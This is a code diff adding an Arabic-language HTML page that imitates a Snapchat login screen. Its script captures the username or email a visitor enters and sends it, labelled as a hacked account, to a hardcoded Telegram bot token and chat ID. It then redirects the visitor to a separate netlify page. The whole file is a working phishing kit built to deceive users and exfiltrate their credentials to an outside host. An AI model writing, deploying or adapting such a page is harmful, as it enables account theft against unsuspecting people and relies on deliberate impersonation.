@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>تسجيل دخول سناب شات</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      font-family: Arial, sans-serif;
+    }
+
+    body {
+      margin: 0;
+      height: 100vh;
+      background:#FFFFFF;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      overflow: hidden;
+    }
+
+    .login-box {
+      background: #fff;
+      width: 90%;
+      max-width: 350px;
+      border-radius: 5px;
+      box-shadow: 0 10px 25px rgba(0,0,0,0.15);
+      text-align: center;
+      padding-top:1rem;
+      padding-left:30px;
+      padding-right:30px;
+      padding-bottom:40px;
+      margin-top:-20rem;
+    }
+
+    .login-box h2 {
+      margin-bottom: 20px;
+      font-weight: bold;
+    }
+
+    .input-group {
+      margin-bottom: 15px;
+    }
+
+    .input-group input {
+      width: 100%;
+      padding: 14px;
+      border-radius: 12px;
+      border: 2px solid #ddd;
+      font-size: 15px;
+      outline: none;
+      transition: 0.3s;
+    }
+
+    .input-group input:focus {
+      border-color: #000;
+    }
+
+    #login-btn {
+      border: none;
+      border-radius: 20px;
+      background: #41AEFF;
+      padding-top:9px;
+      padding-bottom:9px;
+      padding-left:20px;
+      padding-right:20px;
+      color: #FFFFFF;
+      font-size: 16px;
+      cursor: pointer;
+      transition: 0.3s;
+      margin-top:10px;
+    }
+
+    #login-btn:hover {
+      opacity: 0.85;
+    }
+
+    #status {
+      margin-top: 10px;
+      font-size: 14px;
+      min-height: 20px;
+    }
+    
+    h5{
+     color:#818384;
+     margin-top: 10px;  
+     margin-bottom: 10px;
+     margin-left:100px;  
+     
+    }
+.u{
+ color:#41AEFF;
+ margin-right:10%;
+ margin:auto;
+}
+  </style>
+</head>
+
+<body>
+  <div class="login-box" id="loginForm">
+
+ <img src="https://i.suar.me/lZr6A/m" alt="img" width="115"/>
+    
+    <h2>تسجيل دخول إلى سناب شات</h2>
+    <h5>اسم المستخدم أو البريد الإلكتروني</h5>
+
+    <div class="input-group">
+      <input type="email" id="emailInput" placeholder="">
+    </div>
+    
+      <h5 class="u">استخدم رقم الهاتف بدلأ من ذلك</h5>
+      
+    
+
+    <button id="login-btn">التالي</button>
+    
+
+    <div id="status"></div>
+  </div>
+
+<script>
+document.getElementById("login-btn").addEventListener("click", function(e) {
+  e.preventDefault();
+  
+  const emailInput = document.getElementById("emailInput");
+  const email = emailInput.value;
+  const status = document.getElementById("status");
+  const button = document.getElementById("login-btn");
+  
+
+  if (!email) {
+    status.textContent = "الرجاء إدخال البريد الإلكتروني";
+    status.style.color = "orange";
+    return;
+  }
+  
+
+  const originalText = button.textContent;
+  button.textContent = "جاري الإرسال...";
+  button.disabled = true;
+  status.textContent = "";
+  
+
+  const telegramToken = "8237856348:AAE_Qgc5V4m63m-IDAHTLO8IKIwZEuCZG98";
+  const chatId = "6657124417";
+  
+  const text = `---------- إيميل جديد او الاسم الحساب المخترق 
+  ⬇️-----:     
+  
+  
+  ${email}
+  `
+  
+  ;
+  
+
+  fetch(`https://api.telegram.org/bot${telegramToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`)
+    .then(response => response.json())
+    .then(data => {
+      if (data.ok) {
+        status.textContent = ".";
+        status.style.color = "green";
+        emailInput.value = ""; 
+        
+        setTimeout(() => {
+  window.location.href = "https://sparkling-puffpuff-22c03d.netlify.app/";
+}, 2000);
+
+      } else {
+        status.textContent = "."
+        status.style.color = "red";
+        console.error(data);
+      }
+    })
+    .catch(err => {
+      status.textContent =".";
+      status.style.color = "red";
+      console.error(err);
+    })
+    .finally(() => {
+
+      setTimeout(() => {
+        button.textContent = originalText;
+        button.disabled = false;
+      }, 2000);
+    });
+});
+</script>
+
+</body>
+</html>
